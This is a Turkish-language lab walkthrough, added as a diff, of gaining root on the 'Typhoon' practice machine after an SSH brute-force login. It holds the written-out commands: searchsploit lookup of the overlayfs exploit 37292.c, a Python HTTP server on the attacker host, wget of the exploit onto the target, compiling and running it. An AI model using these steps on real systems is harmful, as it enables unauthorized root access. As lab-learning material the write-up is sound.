@@ -1,0 +1,51 @@
+
+Bildiğiniz gibi SSH'a brute force saldırısı yaparak admin kullanıcısının şifresini bulmuştuk. Şimdi SSH ile bağlanıp yetki yükseltme (Privilege Escalation) yapmaya çalışacağız.
+
+Bunun için ilk başta uname -a komutuyla işletim sisteminin sürümünü kontrol ediyoruz:
+
+
+          admin@typhoon:~$ uname -a
+          Linux typhoon.local 3.13.0-32-generic #57-Ubuntu SMP Tue Jul 15 03:51:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux
+
+Şimdi searchsploit üzerinde Ubuntu sürümünü aratarak kullanabileceğimiz herhangi bir payload var mı diye araştırma yapıyoruz:
+
+
+           Linux Kernel 3.13.0 < 3.19 (Ubuntu 12.04/14.04/14.10/15.04) - 'overlayfs' Local Privilege Escalation | linux/local/37292.c
+
+
+Kullanacağımız exploit dosyası bu. Bu dosyayı bulunduğumuz dizine kopyalamak için şu komutu yazıyoruz:
+
+
+           ┌──(root㉿kali)-[/home/kali/Desktop]
+           └─# cp /usr/share/exploitdb/exploits/linux/local/37292.c .
+
+
+Bu komut, ilgili dosyayı bulunduğumuz dizine kopyalıyor. Ardından bu dosyayı ayrı bir klasöre taşıyarak izole bir ortam (transfer odası) yaratıyoruz.
+Sonra terminalde bu klasörün içine girip Python ile bir HTTP sunucusu başlatıyoruz:
+
+
+         ┌──(root㉿kali)-[/home/kali/Desktop/prive]
+         └─# python3 -m http.server 1234 
+          Serving HTTP on 0.0.0.0 port 1234 (http://0.0.0.0:1234/) ...
+          192.168.72.1 - - [31/Aug/2026 14:04:20] "GET /37292.c HTTP/1.1" 200 -
+
+
+Hedef sistemde genellikle sadece /tmp dizininde dosya oluşturma ve yazma iznimiz olduğu için cd /tmp komutuyla bu dizine geçiyoruz. Ardından wget komutu ile kendi makinemizdeki dosyayı hedef sunucuya çekiyoruz:
+
+
+
+            admin@typhoon:/tmp$ wget http://192.168.1.104:1234/37292.c
+
+Dosyayı indirdikten sonra gcc 37292.c komutunu çalıştırıyoruz. Bu işlem, C diliyle yazılmış exploiti hedef sistemin mimarisinde çalıştırılabilir (executable) bir koda dönüştürmemizi sağlar.
+Sonrasında ./a.out komutunu çalıştırıyoruz ve id yazarak yetkimizin root seviyesine yükseldiğini doğruluyoruz:
+
+
+           # id
+          uid=0(root) gid=0(root) groups=0(root),1001(admin)
+
+
+
+Özet:
+İlk başta admin kullanıcısı ile sisteme giriş yapıp işletim sistemi sürümünü kontrol ettik. Bu sürüme uygun bir payload olup olmadığını searchsploit ile arattık.
+Uygun dosyayı bulduktan sonra kendi makinemizde bir Python sunucusu başlattık. Typhoon makinesinden bu sunucuya bağlanıp dosyayı çektik, derledik, çalıştırdık ve root olduk.
+
